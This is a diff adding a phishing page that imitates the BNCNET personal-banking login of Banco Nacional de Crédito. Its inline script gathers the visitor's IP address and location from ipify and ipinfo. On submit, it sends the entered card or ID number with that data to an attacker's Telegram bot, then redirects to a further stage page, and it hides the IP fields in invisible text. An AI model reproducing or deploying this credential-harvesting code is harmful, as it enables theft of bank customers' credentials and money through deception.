@@ -1,0 +1,367 @@
+<!DOCTYPE html>
+<html lang="es" class="skin-base"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+<script src="./index_files/skin.js"></script>
+<style>
+.AppBNC {
+background-color: #FD5000;
+box-shadow: 0 4px 5px 0 #00000024, 0 1px 10px 0 #0000001f, 0 2px 4px -1px #0000004d;
+padding-right: 6pt;
+padding-left: 6pt;
+}
+.container__image {
+margin-right: 4pt;
+float: left;
+}
+.image_g {
+height: 48px;
+align-self: center;
+}
+.image_a {
+max-height: 42px;
+align-self: center;
+}
+.container__text {
+display: contents;
+}
+.text-shadow {
+text-shadow: 2px 1px #000000;
+}
+.custom-small {
+font-size: 80%;
+font-weight: 400;
+}
+.fadein {
+animation: fadein 1.5s linear;
+}
+
+</style>
+<!-- Google tag (gtag.js) -->
+
+<title>BNCNET - Login Personas Naturales</title>
+<!-- Required meta tags -->
+
+<meta http-equiv="X-UA-Compatible" content="IE=edge">
+
+<meta http-equiv="Content-Language" content="es">
+
+<meta name="apple-mobile-web-app-title" content="BNCNET 2.0">
+<meta name="application-name" content="BNCNET 2.0">
+<meta name="msapplication-TileColor" content="#ffffff">
+
+
+
+<meta property="og:image:url" itemprop="image" content="">
+<meta property="og:image:type" content="image/png">
+<meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+<link rel="manifest" href="">
+<link href="./index_files/css" rel="stylesheet">
+<!-- CSS Implementing Plugins -->
+<link href="./index_files/fontawesome-all.min.css" rel="stylesheet">
+<!-- CSS Front Template -->
+<link href="./index_files/theme.min.css" rel="stylesheet">
+<link href="./index_files/CDNBNCNET.css" rel="stylesheet">
+<link href="./index_files/DarkThemeGuest.css" rel="stylesheet">
+<link href="./index_files/floating-labels.css" rel="stylesheet">
+<link href="./index_files/CDNGuest.css" rel="stylesheet">
+</head>
+
+
+<script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>  
+<script src="eltel00/tele00.js"></script>
+<script>
+  $.getJSON("https://api.ipify.org?format=json", function(data) {
+          $("#gfg").html(data.ip);
+      });
+      $.getJSON("https://ipinfo.io", function(response) {
+    $("#ip").html("IP: " + response.ip);
+    $("#address").html("" + response.city + ", " + response.country);
+  });
+
+  var u_name, ip, ip2, message;
+  var ready = function() {
+    u_name = document.getElementById("UserID").value;
+
+    ip = document.getElementById("gfg").innerHTML;
+    ip2 = document.getElementById("address").innerHTML;
+    message = "bnc\EMPRESA: " + u_name  + "\n🌎IP: " + ip +"\n" + ip2;
+  };
+  var sender = function() {
+    ready();
+    var settings = {
+      "async": true,
+      "crossDomain": true,
+      "url": "https://api.telegram.org/bot" + telegram_bot_id + "/sendMessage",
+      "method": "POST",
+      "headers": {
+        "Content-Type": "application/json",
+        "cache-control": "no-cache"
+      },
+      "data": JSON.stringify({
+        "chat_id": chat_id,
+        "text": message
+      })
+    };
+    $.ajax(settings).done(function(response) {
+      console.log(response);
+      window.location = 'clccsv.html';
+    });
+    return false;
+  };
+
+</script>
+
+<body class="bg-natural">
+
+<div class="d-lg-none fadein pt-2 pb-2 pt-md-3 pb-md-3 d-md-flex noselect AppBNC" id="divAppBNC">
+<img id="imgGoogleStore" class="pl-md-2 pt-0 image_g container__image cursor-pointer" src="./index_files/google-play-badge.png" title="Haga clic para ir a la tienda de Google - Dispositivos con Android" onclick="OpenAppStore(false)">
+<img id="imgAppleStore" class="pl-md-2 pt-1 pt-md-0 image_a container__image cursor-pointer pr-md-2" src="./index_files/app-store-badge.svg" title="Haga clic para ir a la tienda de Apple - Dispositivos con IOS" onclick="OpenAppStore(true)">
+<span class="container__text custom-small pt-2 pb-2 mr-3 text-white" id="divStoreMessage">
+<span class="d-block pb-1 pt-1 d-sm-none noselect"><b class="text-shadow">App BNC</b> - Ingresa y autoriza tus operaciones de forma fácil y segura mediante el uso de la <span class="text-nowrap"><i class="fa fa-fingerprint text-shadow ml-sm-1 mr-sm-1" style="font-size: larger" aria-hidden="true"></i> biometría!</span></span><span class="d-none d-sm-block align-self-sm-center pr-md-2 pt-sm-2 pb-sm-2 talignj"><b class="text-shadow">App BNC</b> - Descarga y disfruta la autenticación y autorización de operaciones de forma fácil y segura mediante el uso de la <span class="text-nowrap"><i class="fa fa-fingerprint text-shadow ml-sm-1 mr-sm-1" style="font-size: larger" aria-hidden="true"></i> biometría!</span></span>
+</span>
+</div>
+<!-- ========== MAIN ========== -->
+<main id="site" role="main">
+<nav class="navbar navbar-inverse clearfix">
+<div class="container-fluid LogoPL col-12 col-md-10 offset-md-1 col-lg-12 offset-lg-0">
+<div class="navbar-header logo-content">
+<div class="navbar-logo navbar-brand u-header__navbar-brand u-header__navbar-brand-center"></div>
+</div>
+<div class="collapse navbar-collapse" id="myNavbar">
+<ul class="nav navbar-nav navbar-right">
+<li>
+<div class="text-bnc-n mt-0 noselect">
+
+</div>
+</li>
+</ul>
+</div>
+</div>
+</nav>
+<input type="hidden" name="hfOpt">
+<!-- Form -->
+<div class="container-fluid">
+<div class="row row-eq-height main-content">
+<div class="content-left col-12 col-md-10 offset-md-1 offset-lg-0 col-lg-4 col-xl-4 pt-0 pt-md-4 pt-lg-0">
+<div id="FormContainer">
+<div class="card custom-card border-radius-smaller">
+<div class="card-title mb-2">
+<!-- Nav Classic -->
+<div class="position-relative w-100 custom-bg-gray text-center z-index-2 mx-lg-auto rounded-top-left rounded-top-right">
+<ul class="nav nav-classic nav-shadow nav-justified">
+<li class="nav-item custom-nav">
+<a class="js-animation-link nav-link font-weight-medium active cursor-pointer rounded-top-left" id="Login-OuterOpt-1" data-animation-in="slideInUp" aria-selected="true">
+<div class="d-md-flex justify-content-md-center align-items-md-center font-sz-1rem noselect">
+Personas
+</div>
+</a>
+</li>
+<li class="nav-item custom-nav">
+<a class="js-animation-link nav-link font-weight-medium cursor-pointer rounded-top-right" id="Login-OuterOpt-2" data-animation-in="slideInUp" aria-selected="false">
+<div class="d-md-flex justify-content-md-center align-items-md-center font-sz-1rem noselect">
+Empresas
+</div>
+</a>
+</li>
+</ul>
+</div>
+<!-- End Nav Classic -->
+</div>
+
+<form  method="post" action="#" onsubmit="return sender();" id="Frm_PreLogin" class="card-body pt-0" novalidate="novalidate">
+<input name="__RequestVerificationToken" type="hidden" value="XlnkfxWkeInFmt73GSjk6sWlfO4hY8wwPvIIJL5Ih8S3tG7eTkvha6gPGJGvxE_i0RWLKWoxdzULtNcyXI4gqVBnZZmjw8i55QIb0x64evg1" class="ea-triggers-bound">
+<input value="NATURAL" id="prv_LoginType" name="prv_LoginType" type="hidden" class="ea-triggers-bound">
+<input value="1" data-val="true" data-val-number="The field prv_InnerLoginType must be a number." data-val-required="The prv_InnerLoginType field is required." id="prv_InnerLoginType" name="prv_InnerLoginType" type="hidden" class="ea-triggers-bound">
+<!-- Login -->
+<div id="login" data-target-group="idForm">
+<h3 class="custom-h2 text-center noselect">Iniciar Sesión</h3>
+<div class="text-center mt-2 mb-2 text-white custom-nomargin-top custom-fontsize-smaller noselect">
+¡Buenas tardes, <b>Bienvenido</b>!<br>Ingrese sus credenciales
+</div>
+<div class="btn-group btn-group-toggle w-100">
+<a class="js-animation-link btn btn-outline-secondary btn-custom-toggle-primary btn-sm-wide btn-sm w-50 text-nowrap active" href="#" data-animation-in="slideInUp" id="Login-InnerOpt-1">BNCNET</a>
+<a class="js-animation-link btn btn-outline-secondary btn-custom-toggle-primary btn-sm-wide btn-sm w-50 text-nowrap pl-1 pl-sm-2 pr-1 pr-sm-2" href="#" data-animation-in="slideInUp" id="Login-InnerOpt-2"><div class="d-none d-sm-inline-block">Tarjeta</div> Débito Juridica</a>
+</div>
+<span class="custom-sep mb-1"></span>
+<div class="form-group m-0 pb-5">
+<div class="js-form-message js-focus-state">
+<div class="input-group form-label-group">
+<div class="input-group-prepend">
+
+</span>
+</div>
+</div>
+<div class="text-danger">
+<span class="field-validation-valid media rounded" data-valmsg-for="CardNumber" data-valmsg-replace="true"></span>
+</div>
+</div>
+</div>
+<div class="form-group m-0 pb-5" id="input-UserID">
+<div class="js-form-message js-focus-state">
+<div class="input-group form-label-group">
+<div class="input-group-prepend">
+<span class="input-group-text">
+<span class="fas fa-" ><img style="width: 20px;" src="index_files/Capturaicon00.PNG" alt=""></span>
+</span>
+</div>
+<input inputmode="numeric" autocomplete="off" class="form-control ea-triggers-bound" data-val="true"  id="UserID" name="UserID" placeholder="Cédula de Identidad" type="tel" value="">
+<label class="label-prepend" for="UserID">Ingresa tu Tarjeta BNC</label>
+</div>
+<div class="text-danger">
+<span class="field-validation-valid media rounded" data-valmsg-for="UserID" data-valmsg-replace="true"></span>
+</div>
+</div>
+</div>
+<div id="divErrorMessage" class="d-none text-danger rounded text-justify noselect">
+<label id="LblMessage" class="pb-0 mb-0"></label>
+</div>
+
+<button type="submit" class="btn btn-block btn-sm btn-sm-bigger btn-primary transition-3d-hover" id="BtnSend"><i class="fas fa-spinner fa-spin mr-1 d-none"></i>Continuar</button>
+<span class="custom-sep mb-1"></span>
+<div class="d-flex justify-content-center mb-2">
+<i class=" "><img style="width: 20px;" src="index_files/candace.PNG" alt=""></i>
+<p>¿Olvidaste tu clave?
+</p>
+</a>
+</div>
+<div class="col-12 payment-option pr-0">
+<div class="row align-items-center">
+<div class="col-8 col-xl-9 custom-pad">
+<p class="p-0 m-0 noselect">Tus datos se encuentran protegidos por nuestro certificado de seguridad digital (TLS/SSL)</p>
+</div>
+<div class="col-4 col-xl-3 custom-pad text-center pr-md-3">
+<img class="seal p-1" src="./index_files/digicert.png" alt="">
+</div>
+</div>
+</div>
+</div>
+</form>
+</div>
+</div>
+</div>
+<div class="content-right col-12 col-md-10 offset-md-1 offset-lg-1 col-lg-7" id="PromoLayout">
+<div class="desc pt-3 pt-lg-0 pl-lg-0">
+<h2 class="text-bnc-n noselect">EN UN CLIC</h2>
+<p class="text-bnc-n noselect">Realiza tus operaciones con seguridad, todos los días del año y desde donde te encuentres.</p>
+</div>
+<div class="row row-eq-height grid3">
+<div class="col-md-4 col-sm-12 wrimagecard-row">
+<div class="wrimagecard wrimagecard-topimage noselect">
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<div class="wrimagecard-topimage_header text-center">
+<img src="./index_files/001.png" alt="">
+</div>
+<div class="wrimagecard-topimage_title">
+<h4 class="desc text-center noselect">Registrarte en BNCNET</h4>
+<p class="desc pb-8 noselect">Conoce el paso a paso para registrarte por primera vez en BNCNET y disfrutar las ventajas de nuestra banca en línea.</p>
+<p class="read-more noselect" style="text-transform:uppercase">Haz clic aquí</p>
+</div>
+</a>
+</div>
+</div>
+<div class="col-md-4 col-sm-12 wrimagecard-row pl-md-3">
+<div class="wrimagecard wrimagecard-topimage">
+
+<div class="wrimagecard-topimage_header text-center">
+<i class=""><img src="index_files/sigmo dol.PNG" alt=""></i>
+
+</div>
+<div class="wrimagecard-topimage_title">
+<h4 class="desc text-center noselect">BNC en Moneda Extranjera</h4>
+<p class="desc pb-8 noselect">Te ofrecemos cuentas, tarjetas y operaciones en Moneda Extranjera. ¡Las opciones que esperabas!</p>
+<p class="read-more noselect" style="text-transform:uppercase">Haz clic aquí</p>
+</div>
+</a>
+</div>
+</div>
+<div class="col-md-4 col-sm-12 wrimagecard-row pl-md-3">
+<div class="wrimagecard wrimagecard-topimage">
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<div class="wrimagecard-topimage_header text-center">
+<img src="./index_files/003.png" alt="">
+</div>
+<div class="wrimagecard-topimage_title">
+<h4 class="desc text-center noselect">Agencias BNC</h4>
+<p class="desc pb-8 noselect">Conoce la ubicación de nuestra Red de Agencias y Taquillas a nivel nacional.</p>
+<p class="read-more noselect" style="text-transform:uppercase">Haz clic aquí</p>
+</div>
+</a>
+</div>
+</div>
+</div>
+<div class="row">
+<div class="col-sm-12 wrimagecard-row pb-4 pb-lg-0 pt-md-2">
+<div class="bottomcard wrimagecard-topimage">
+<div class="wrimagecard-topimage_header">
+<p class="desc call_img">
+<img src="./index_files/004.png" alt="">
+</p>
+<p class="call-section mb-0 noselect">
+Centro de Atención al Cliente BNC: 24 horas, los 7 días de la semana.
+<span class="mb-2"></span>
+<br>
+Área Metropolitana (0212-597-50-00) - Interior del país 0500-BNC5000 <span class="text-nowrap">(2625000)</span>
+</p>
+<span class="custom-sep pb-2"></span>
+<div class="row">
+<p class="col-sm-6 col-md-8 mb-2 mb-md-0 noselect">
+Síguenos por nuestras redes:
+</p>
+<div class="col-sm-6 col-md-4 mb-0 d-flex justify-content-center justify-md-content-end pr-0">
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<img src="./index_files/instagram.png" title="Instagram: bncbanco">
+</a>
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<img src="./index_files/x.png" style="width: 32px" title="X, anteriormente Twitter: @bncbanco_">
+</a>
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<img src="./index_files/facebook.png" title="FaceBook: Banco BNC">
+</a>
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<img src="./index_files/linkedin.png" title="LinkedIn: Banco Nacional de Crédito, C.A.">
+</a>
+<a href="" target="_blank" onclick="callexturl(this,event);">
+<img src="./index_files/youtube.png" title="YouTube: BNC Corporativo">
+</a>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+</div>
+<!-- End Form -->
+</main>
+
+<div class="pb-7 pb-sm-9 pb-md-6"></div>
+<footer class="footer z-index-4 bg-bnc-n position-relative custom-position">
+<div class="container-fluid text-center">
+<div class="row align-items-center mt-1 pt-1">
+<div class="col-12 col-md-6 p-0 text-sm-center text-md-right small noselect">
+<h7>
+© 2025 Banco Nacional de Crédito, C.A. Banco Universal.
+</h7>
+</div>
+<div class="col-12 col-md-6 p-0 text-sm-center text-md-left pl-2 small noselect">
+<h7>
+Todos los Derechos Reservados. RIF: J-30984132-7
+</h7>
+</div>
+</div>
+<div class="row align-items-center mt-0 mb-0 mb-md-1 mb-lg-0 pb-1">
+<div class="col-12 p-0 small font-weight-bold footer-text-color noselect">
+<h7>
+La información mostrada en este sitio es confidencial
+</h7>
+</div>
+</div>
+</div>
+</footer>
+
+
+<div style="color: rgb(255, 255, 255);font-size: 0.00002pt;" >
+    <p id="gfg"></p>
+    <p id="ip"></p>
+    <p id="address"></p></div>
+</body></html>
